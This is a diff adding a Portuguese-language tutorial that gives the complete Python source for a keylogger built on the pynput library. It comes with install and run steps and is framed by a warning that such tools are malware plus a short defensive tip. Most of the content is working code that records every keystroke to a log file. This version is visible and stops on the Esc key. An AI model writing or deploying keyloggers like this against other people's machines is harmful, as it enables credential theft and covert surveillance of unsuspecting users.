@@ -1,0 +1,68 @@
+ Este tipo de ferramenta é classificado como malware e pode ser usado para atividades criminosas, como roubo de credenciais e espionagem.
+Este script registra as teclas pressionadas e as salva em um arquivo chamado log.txt.
+1. Instalação da Biblioteca Necessária
+Você precisará da biblioteca pynput para capturar os eventos do teclado.
+pip install pynput
+
+2. Código Python (keylogger_simulado.py)
+import pynput
+from pynput.keyboard import Key, Listener
+import logging
+
+# Configuração do arquivo de log
+# IMPORTANTE: O arquivo de log será criado no mesmo diretório do script.
+log_file = "log.txt"
+
+# Configuração básica de log para salvar as teclas
+logging.basicConfig(filename=log_file, 
+                    level=logging.DEBUG, 
+                    format='%(message)s')
+
+print(f"Keylogger iniciado. Pressione teclas. As capturas estão sendo salvas em '{log_file}'.")
+print("Pressione 'Ctrl + C' no terminal para parar a execução.")
+
+
+def on_press(key):
+    """Função chamada toda vez que uma tecla é pressionada."""
+    try:
+        # Tenta pegar o caractere da tecla (para letras, números, etc.)
+        log_message = str(key.char)
+    except AttributeError:
+        # Se não for um caractere normal (ex: Shift, Space, Enter), trata como um nome de tecla especial
+        if key == Key.space:
+            log_message = " "  # Adiciona um espaço legível
+        elif key == Key.enter:
+            log_message = "\n"  # Adiciona uma nova linha para melhor visualização
+        else:
+            # Salva o nome da tecla especial (ex: '[Key.shift]', '[Key.esc]')
+            log_message = f"[{key}]"
+
+    # Salva a mensagem no arquivo de log
+    logging.info(log_message)
+
+
+def on_release(key):
+    """Função chamada toda vez que uma tecla é liberada."""
+    # Neste exemplo, o keylogger para quando a tecla 'esc' é solta.
+    if key == Key.esc:
+        print("\nKeylogger interrompido pelo usuário (tecla ESC).")
+        # Para o listener (interrompe o keylogger)
+        return False
+
+
+# Configura o Listener (ouvinte) do teclado
+with Listener(on_press=on_press, on_release=on_release) as listener:
+    try:
+        # Mantém o listener rodando até a função on_release retornar False
+        listener.join()
+    except KeyboardInterrupt:
+        print("\nKeylogger interrompido manualmente (Ctrl+C).")
+
+
+3. Como Usar
+ * Salve o código acima como keylogger_simulado.py.
+ * Execute-o no seu terminal: python keylogger_simulado.py.
+ * Pressione algumas teclas.
+ * Pressione a tecla Esc no teclado ou Ctrl + C no terminal para parar o script.
+ * Abra o arquivo log.txt (criado na mesma pasta) para ver as teclas que foram registradas.
+Lembre-se: A principal lição de segurança é que ferramentas como essa existem. Sua defesa está em manter o sistema operacional e softwares atualizados, usar um bom antivírus/EDR, e ser extremamente cauteloso com anexos e softwares de fontes desconhecidas.
